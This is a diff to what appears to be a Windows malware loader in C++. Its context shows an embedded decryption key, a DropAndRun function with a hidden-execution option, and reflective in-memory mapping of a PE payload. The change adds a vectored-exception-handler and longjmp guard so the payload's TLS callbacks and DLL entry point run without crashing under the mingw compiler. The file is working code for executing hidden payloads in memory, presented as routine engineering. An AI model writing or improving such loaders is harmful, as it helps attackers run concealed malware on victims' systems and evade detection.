@@ -11,6 +11,7 @@
 #include <cstdio>
 #include <cstdarg>
 #include <cstdint>
+#include <setjmp.h>
 #include <winternl.h>
 
 #define DECRYPTION_KEY "DECRYPTION_KEY_PLACEHOLDER"
@@ -429,6 +430,55 @@ bool DropAndRun(const std::vector<uint8_t>& data, bool hidden) {
 // ---------------------------------------------------------------------------
 // in-memory execution
 // ---------------------------------------------------------------------------
+// mingw's g++ does not accept MSVC's __try/__except in C++, so the same job is
+// done with a vectored handler + longjmp. One path for both compilers.
+static jmp_buf g_guardJmp;
+static volatile LONG g_guardCode = 0;
+static volatile LONG g_guardArmed = 0;
+
+static LONG CALLBACK GuardHandler(PEXCEPTION_POINTERS info) {
+    if (!g_guardArmed) return EXCEPTION_CONTINUE_SEARCH;
+    g_guardArmed = 0;
+    g_guardCode = (info && info->ExceptionRecord) ? (LONG)info->ExceptionRecord->ExceptionCode : 0;
+    longjmp(g_guardJmp, 1);
+    return EXCEPTION_CONTINUE_SEARCH; // not reached
+}
+
+typedef void (*GuardThunk)(void* arg);
+
+static bool GuardedRun(GuardThunk thunk, void* arg, LONG* code) {
+    PVOID handler = AddVectoredExceptionHandler(1, GuardHandler);
+    g_guardCode = 0;
+    g_guardArmed = 1;
+
+    if (setjmp(g_guardJmp) == 0) {
+        thunk(arg);
+        g_guardArmed = 0;
+        if (handler) RemoveVectoredExceptionHandler(handler);
+        return true;
+    }
+
+    g_guardArmed = 0;
+    if (handler) RemoveVectoredExceptionHandler(handler);
+    if (code) *code = g_guardCode;
+    return false;
+}
+
+// entry point call
+static void* g_entryFn = NULL;
+static void* g_entryBase = NULL;
+static void EntryThunk(void*) {
+    typedef BOOL(WINAPI* EntryFn)(HINSTANCE, DWORD, LPVOID);
+    ((EntryFn)g_entryFn)((HINSTANCE)g_entryBase, DLL_PROCESS_ATTACH, NULL);
+}
+
+// TLS callback call
+static PIMAGE_TLS_CALLBACK g_tlsCb = NULL;
+static void* g_tlsBase = NULL;
+static void TlsThunk(void*) {
+    g_tlsCb((PVOID)g_tlsBase, DLL_PROCESS_ATTACH, NULL);
+}
+
 struct MapResult {
     bool ok;
     uint8_t* base;
@@ -666,12 +716,15 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
         if (tls->AddressOfCallBacks) {
             PIMAGE_TLS_CALLBACK* cb = (PIMAGE_TLS_CALLBACK*)(uintptr_t)tls->AddressOfCallBacks;
             for (int i = 0; cb && cb[i] && i < 64; i++) {
-                __try {
-                    cb[i]((PVOID)base, DLL_PROCESS_ATTACH, NULL);
+                LONG cbCode = 0;
+                g_tlsCb = cb[i];
+                g_tlsBase = base;
+                if (GuardedRun(TlsThunk, NULL, &cbCode)) {
                     mr->tlsCallbacks++;
-                } __except (EXCEPTION_EXECUTE_HANDLER) {
-                    Trace("[trace] map: TLS callback %d faulted 0x%08lX", i, (unsigned long)GetExceptionCode());
+                } else {
+                    Trace("[trace] map: TLS callback %d faulted 0x%08lX", i, (unsigned long)cbCode);
                 }
+                g_tlsCb = NULL;
             }
             Trace("[trace] map: %d TLS callbacks run", mr->tlsCallbacks);
         }
@@ -715,16 +768,15 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
 
 // ---------------------------------------------------------------------------
 static bool CallMappedEntry(void* entryAddr, uint8_t* base) {
-    typedef BOOL(WINAPI* EntryFn)(HINSTANCE, DWORD, LPVOID);
-    EntryFn entry = (EntryFn)entryAddr;
-    __try {
-        entry((HINSTANCE)base, DLL_PROCESS_ATTACH, NULL);
-        Trace("[trace] entry returned");
-    } __except (EXCEPTION_EXECUTE_HANDLER) {
-        Trace("[trace] entry faulted 0x%08lX", (unsigned long)GetExceptionCode());
-        return false;
-    }
-    return true;
+    LONG code = 0;
+    g_entryFn = entryAddr;
+    g_entryBase = base;
+    bool ok = GuardedRun(EntryThunk, NULL, &code);
+    g_entryFn = NULL;
+    g_entryBase = NULL;
+    if (ok) Trace("[trace] entry returned");
+    else Trace("[trace] entry faulted 0x%08lX", (unsigned long)code);
+    return ok;
 }
 
 int main(int argc, char* argv[]) {
